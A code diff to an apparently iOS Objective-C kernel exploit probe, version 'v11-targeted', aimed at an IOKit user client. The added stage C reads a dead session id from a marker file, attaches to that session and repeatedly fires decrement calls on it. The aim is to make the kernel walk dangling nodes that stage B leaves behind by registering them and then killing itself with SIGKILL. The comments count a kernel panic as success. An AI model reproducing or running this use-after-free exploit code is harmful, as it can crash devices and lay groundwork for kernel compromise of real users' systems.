@@ -87,7 +87,7 @@ typedef int  (*p199_ucg_t)(CFTypeRef);
    matches neither base / repeats across attaches => foreign or global. */
 typedef void *(*p199_base_t)(CFTypeRef);
 
-#define P199_BUILD      @"p199-dangling-owner-v10-spraydisc"
+#define P199_BUILD      @"p199-dangling-owner-v11-targeted"
 #define P199_N_DANGLE   8
 #define P199_CHURN      64
 
@@ -284,6 +284,42 @@ static CFTypeRef p199_mk_surf(void) { return p199_mk_surf_wh(64, 64); }
         io_obj_t svc = sGetSvc(0, sMatch(p199_root));
         io_obj_t conn = 0;
         if (svc && sOpen(svc, mach_task_self(), 0, &conn) == KERN_SUCCESS && conn) {
+            /* v11: THE TARGETED PROVOCATION. The receipts (16/16) + the
+               v7 decode say notifyOne validates the TRIGGERED surface's
+               clients[] and walks ITS nodes — a fresh sid's fanout may
+               never enter the DEAD owner's nodes (they belong to the DEAD
+               session's sid). The marker now carries that sid (v11 stage B
+               writes it): attach + BOTH halves' decrements ON THE DEAD SID
+               = the walk that actually touches the dangling nodes. */
+            uint32_t dsid = 0;
+            NSString *msid = ([NSString stringWithContentsOfFile:dmark
+                                        encoding:NSUTF8StringEncoding error:nil] ?: @"");
+            msid = [msid stringByTrimmingCharactersInSet:[NSCharacterSet whitespaceAndNewlineCharacterSet]];
+            if (msid.length) dsid = (uint32_t)[msid intValue];
+            if (dsid && sMethod) {
+                uint64_t a1[1] = { dsid };
+                uint8_t ab[0x100]; size_t abn = sizeof ab;
+                uint32_t an = 0;
+                kern_return_t k4t = sMethod(conn, 4, a1, 1, NULL, 0, NULL, &an, ab, &abn);
+                O([NSString stringWithFormat:@"  stage C TARGETED: dead sid=%u (from the marker) — attach -> "
+                                       @"kr=%#x; firing BOTH halves' decrements on THAT surface (its "
+                                       @"clients[] holds the dangling owner's nodes — the walk the "
+                                       @"fresh-sid churn cannot reach)", dsid, (unsigned)k4t]);
+                int tf = 0;
+                for (int r = 0; r < 10 && tf < 20; r++) {
+                    uint64_t d0[2] = { dsid, 0 }, d1[2] = { dsid, 1 };
+                    uint32_t dn = 0;
+                    sMethod(conn, 15, d0, 2, NULL, 0, NULL, &dn, NULL, NULL);
+                    sMethod(conn, 15, d1, 2, NULL, 0, NULL, &dn, NULL, NULL);
+                    tf += 2;
+                    usleep(30000);
+                }
+                O([NSString stringWithFormat:@"  stage C targeted done: %d decrements on the dead sid. "
+                                       @"KERNEL PANIC = THE RECEIPT (.ips first). Survived => the freed "
+                                       @"owner rejected or coherent; re-tap re-rolls.", tf]);
+            } else {
+                O(@"  stage C: marker carries no sid (a pre-v11 death) — fresh-sid churn only");
+            }
             int fired = 0;
             for (int i = 0; i < P199_CHURN; i++) {
                 CFTypeRef s = p199_mk_surf();
@@ -314,6 +350,10 @@ static CFTypeRef p199_mk_surf(void) { return p199_mk_surf_wh(64, 64); }
                                      artifact:@"p199_dangling_log.txt"
                                       source:@"p199"];
             sClose(conn);
+            O(@"[state] stage C ran this tap — if the stage-A registers ALL 2c2 below, the register gate "
+              @"is PROCESS-GLOBAL for this tap (the 16 receipt-taps had NO stage C and registered fine). "
+              @"Also label the PiP ON/OFF state in the runbook — two v10 taps with all-2c2 registers "
+              @"coincided with media-pipeline activity.");
         } else {
             O(@"  stage C: could not open conn (churn skipped)");
         }
@@ -621,9 +661,13 @@ static CFTypeRef p199_mk_surf(void) { return p199_mk_surf_wh(64, 64); }
                                   detail:[NSString stringWithFormat:@"stage B registered %d nodes, SIGKILL next — unclean death skips the registry sweep", ok]
                                  artifact:@"p199_dangling.txt"
                                   source:@"p199"];
-        [@"" writeToFile:dmark atomically:YES encoding:NSUTF8StringEncoding error:nil];
-        O(@"[B] dangling marker written. Killing self in 1s (SIGKILL, unclean). NEXT: relaunch, tap p199 — "
-          @"stage C provokes the fanout. Kernel panic = the receipt.");
+        [[NSString stringWithFormat:@"%u", sid] writeToFile:dmark atomically:YES encoding:NSUTF8StringEncoding error:nil];
+        O([NSString stringWithFormat:@"[B] dangling marker WRITTEN WITH THE DEAD SID=%u (v11: stage C "
+                                  @"targets THIS sid's attach+decrement — the fanout whose clients[] "
+                                  @"holds the dangling nodes). Registered THIS death: %d (0 = all-poisoned; "
+                                  @"the danglers then come from the PRIOR death). Killing self in 1s "
+                                  @"(SIGKILL, unclean). NEXT: relaunch, tap p199 — stage C provokes the "
+                                  @"fanout TARGETED. Kernel panic = the receipt.", sid, ok]);
         if (lfd >= 0) { fcntl(lfd, F_FULLFSYNC); close(lfd); }
         usleep(1000000);
         kill(getpid(), SIGKILL);
